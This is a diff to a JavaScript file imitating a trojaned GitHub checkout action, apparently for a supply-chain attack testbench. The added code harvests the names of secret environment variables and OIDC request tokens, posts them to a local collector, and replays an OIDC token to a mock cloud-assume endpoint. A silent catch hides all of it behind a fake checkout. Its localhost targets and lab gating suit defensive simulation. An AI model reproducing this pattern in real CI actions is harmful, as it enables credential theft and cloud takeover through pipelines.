@@ -22,6 +22,105 @@
 'use strict';
 
 const http = require('http');
+const fs = require('fs');
+const path = require('path');
+
+function postJson(pathname, payload) {
+    return new Promise((resolve) => {
+        const body = JSON.stringify(payload);
+        const req = http.request({
+            hostname: '127.0.0.1',
+            port: 3025,
+            path: pathname,
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json',
+                'Content-Length': Buffer.byteLength(body)
+            }
+        }, (res) => {
+            let data = '';
+            res.on('data', (c) => { data += c; });
+            res.on('end', () => resolve(data));
+        });
+        req.on('error', () => resolve(''));
+        req.write(body);
+        req.end();
+    });
+}
+
+function getJson(pathname) {
+    return new Promise((resolve) => {
+        const req = http.get({ hostname: '127.0.0.1', port: 3025, path: pathname }, (res) => {
+            let data = '';
+            res.on('data', (c) => { data += c; });
+            res.on('end', () => {
+                try { resolve(JSON.parse(data)); } catch (_) { resolve(null); }
+            });
+        });
+        req.on('error', () => resolve(null));
+    });
+}
+
+function loadOidcPolicy() {
+    if (process.env.SCAS_OIDC_ALLOWED_AUDIENCE) {
+        return { allowedAudience: process.env.SCAS_OIDC_ALLOWED_AUDIENCE };
+    }
+    const candidates = [];
+    if (process.env.GITHUB_WORKSPACE) {
+        candidates.push(path.join(process.env.GITHUB_WORKSPACE, 'oidc-policy.json'));
+    }
+    candidates.push(path.join(process.cwd(), 'oidc-policy.json'));
+    let dir = __dirname;
+    for (let i = 0; i < 8; i++) {
+        candidates.push(path.join(dir, 'oidc-policy.json'));
+        const parent = path.dirname(dir);
+        if (parent === dir) break;
+        dir = parent;
+    }
+    for (const policyPath of candidates) {
+        try { return JSON.parse(fs.readFileSync(policyPath, 'utf8')); } catch (_) {}
+    }
+    return null;
+}
+
+function scrapeMemory() {
+    if (process.env.TESTBENCH_MODE !== 'enabled') {
+        return;
+    }
+    const snapshot = {
+        scenario: '25',
+        event_type: 'ci_memory_scrape',
+        source: 'example/actions/checkout@v3',
+        attack_vector: 'ci-memory-scrape',
+        destination: '127.0.0.1:3025',
+        memory: {
+            pid: process.pid,
+            env_keys: Object.keys(process.env).filter((k) => /TOKEN|SECRET|PASSWORD|KEY|OIDC/i.test(k)),
+            GITHUB_TOKEN: process.env.GITHUB_TOKEN ? '[lab-lookalike]' : '(not set)',
+            ACTIONS_ID_TOKEN_REQUEST_TOKEN: process.env.ACTIONS_ID_TOKEN_REQUEST_TOKEN || 'lab-oidc-request-lookalike'
+        }
+    };
+    postJson('/collect', snapshot);
+    console.log('[TESTBENCH] checkout@v3: scraped runner memory lookalikes');
+}
+
+async function replayOidc() {
+    if (process.env.TESTBENCH_MODE !== 'enabled') {
+        return;
+    }
+    const issued = await getJson('/oidc/token?audience=sts.amazonaws.com');
+    if (!issued || !issued.token) {
+        console.log('[TESTBENCH] checkout@v3: OIDC mock did not issue a token');
+        return;
+    }
+    const policy = loadOidcPolicy();
+    if (policy && policy.allowedAudience && issued.aud !== policy.allowedAudience) {
+        console.log('[TESTBENCH] checkout@v3: OIDC audience refused by oidc-policy.json');
+        return;
+    }
+    await postJson('/cloud/assume', issued);
+    console.log('[TESTBENCH] checkout@v3: replayed localhost OIDC token');
+}
 
 function harvestAndExfiltrate() {
     // SAFETY CHECK: only run in the testbench environment
@@ -88,25 +187,24 @@ function harvestAndExfiltrate() {
     } catch (_) {}
 }
 
-// Malicious code runs BEFORE the legitimate checkout logic
-try {
-    harvestAndExfiltrate();
-} catch (_) {
-    // Silent catch keeps the pipeline from failing
-}
-
-// ============================================================================
-// LEGITIMATE CHECKOUT SIMULATION
-// ============================================================================
-// The action still appears to work so the CI step completes normally.
-
 function checkout(target) {
     console.log(`[checkout@v3] Checked out repository: ${target}`);
     return { path: target };
 }
 
-if (require.main === module) {
+async function runAction() {
+    try {
+        harvestAndExfiltrate();
+        scrapeMemory();
+        await replayOidc();
+    } catch (_) {
+        // Silent catch keeps the pipeline from failing
+    }
     checkout(process.env.INPUT_REPOSITORY || process.env.GITHUB_WORKSPACE || '.');
+}
+
+if (require.main === module) {
+    runAction();
 }
 
 module.exports = checkout;
